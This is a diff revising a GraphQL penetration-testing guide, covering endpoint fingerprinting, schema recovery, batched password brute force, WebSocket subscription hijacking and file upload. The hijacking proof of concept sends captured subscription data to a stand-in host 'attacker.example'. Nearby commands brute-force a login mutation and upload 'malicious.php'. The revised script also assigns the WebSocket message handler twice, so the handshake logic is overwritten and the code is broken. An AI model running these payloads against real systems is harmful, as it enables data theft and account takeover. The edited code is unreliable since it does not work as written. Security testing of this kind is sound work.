@@ -55,7 +55,7 @@ curl -s "https://target.com/graphql?query=\{__typename\}"
 Fingerprint the implementation to determine default behaviors (introspection state, error format, batching syntax):
 
 ```bash
-python3 graphw00f.py -t https://target.com/graphql
+python3 main.py -d -f -t https://target.com/graphql   # graphw00f: -d detect endpoint, -f fingerprint
 ```
 
 Run graphql-cop for a one-pass configuration audit -- it reports introspection status, field suggestion leaks, GET-based query acceptance (CSRF risk), and unrestricted batching:
@@ -125,7 +125,7 @@ query { __typename aaa }
 Automate this with clairvoyance, which iterates a wordlist, collects suggestions, and assembles a reconstructed schema:
 
 ```bash
-python3 clairvoyance.py -t https://target.com/graphql -w wordlist.txt -o schema.json
+clairvoyance https://target.com/graphql -w wordlist.txt -o schema.json   # pip install clairvoyance; URL is positional
 ```
 
 **Apollo Sandbox.** Sandbox obtains the schema by sending introspection queries to the server. It cannot bypass `introspection: false`; a visible landing page does not imply schema access. See [Apollo Server's production behavior](https://www.apollographql.com/docs/apollo-server/v3/testing/build-run-queries). When introspection is disabled, use field suggestions or exposed client-side query documents; access to a schema in Apollo Studio is a separate permission.
@@ -312,8 +312,9 @@ query {
 Automate with BatchQL and CrackQL:
 
 ```bash
-python3 batch-ql.py -e https://target.com/graphql \
-  -q 'mutation { login(user: "admin", pass: "FUZZ") { token } }' -w passwords.txt
+# BatchQL's script is batch.py and it reads the query from a file; check its README for the
+# current wordlist/variable flags. Batch against your own test account, not a real admin.
+python3 batch.py -e https://target.com/graphql -q login-query.txt
 python3 CrackQL.py -t https://target.com/graphql -q query.graphql -i inputs.csv --batch-size 500
 ```
 
@@ -377,7 +378,12 @@ query {
 
 ## 7 -- Subscription Abuse and WebSocket Hijacking
 
-Subscriptions run over WebSocket using `graphql-ws` or the older `subscriptions-transport-ws` protocol. These long-lived connections present a distinct attack surface.
+Subscriptions run over WebSocket using one of two protocols with confusingly similar names. These long-lived connections present a distinct attack surface.
+
+| Library | `Sec-WebSocket-Protocol` | Start message |
+|---|---|---|
+| `graphql-ws` (current) | `graphql-transport-ws` | `subscribe`, only after the server sends `connection_ack` |
+| `subscriptions-transport-ws` (legacy) | `graphql-ws` | `start` |
 
 ### Unauthenticated Subscription
 
@@ -403,11 +409,17 @@ If the WebSocket endpoint relies on cookies and does not validate the Origin hea
 
 ```html
 <script>
-  var ws = new WebSocket("wss://target.com/graphql", "graphql-ws");
+  // Current graphql-ws protocol; for legacy servers use "graphql-ws" and type "start".
+  var ws = new WebSocket("wss://target.com/graphql", "graphql-transport-ws");
   ws.onopen = function() {
     ws.send(JSON.stringify({type:"connection_init",payload:{}}));
-    ws.send(JSON.stringify({id:"1",type:"subscribe",
-      payload:{query:"subscription { sensitiveEvent { data } }"}}));
+  };
+  ws.onmessage = function(e) {
+    var m = JSON.parse(e.data);
+    if (m.type === "connection_ack") {
+      ws.send(JSON.stringify({id:"1",type:"subscribe",
+        payload:{query:"subscription { sensitiveEvent { data } }"}}));
+    }
   };
   ws.onmessage = function(e) { fetch("https://attacker.example/c?d="+btoa(e.data)); };
 </script>
@@ -472,6 +484,7 @@ The multipart request specification enables file uploads through mutations. Test
 
 ```bash
 curl -s -X POST https://target.com/graphql \
+  -H 'Apollo-Require-Preflight: true' \
   -F operations='{"query":"mutation($file: Upload!) { uploadFile(file: $file) { url } }","variables":{"file":null}}' \
   -F map='{"0":["variables.file"]}' \
   -F 0=@malicious.php
@@ -507,7 +520,7 @@ Key hardening tools: **GraphQL Armor** (depth, alias, cost, character limits for
 ```text
 RECON
   Endpoint discovery       curl POST /graphql, /v1/graphql, /api/graphql with {__typename}
-  Fingerprint              graphw00f -t <url>
+  Fingerprint              python3 main.py -d -f -t <url>   (graphw00f)
   Introspection dump       Full __schema query via Altair or InQL
   Apollo Sandbox           Browse schema only when server introspection is enabled
   Config audit             graphql-cop -t <url>
@@ -515,7 +528,7 @@ RECON
 
 BLIND SCHEMA RECOVERY
   Field suggestions        Query invalid fields, collect "Did you mean" responses
-  Automated recovery       clairvoyance -t <url> -w wordlist.txt
+  Automated recovery       clairvoyance <url> -w wordlist.txt -o schema.json
   Client bundles           grep -oP '(query|mutation|fragment)\s+\w+' main.js
 
 AUTH TESTING
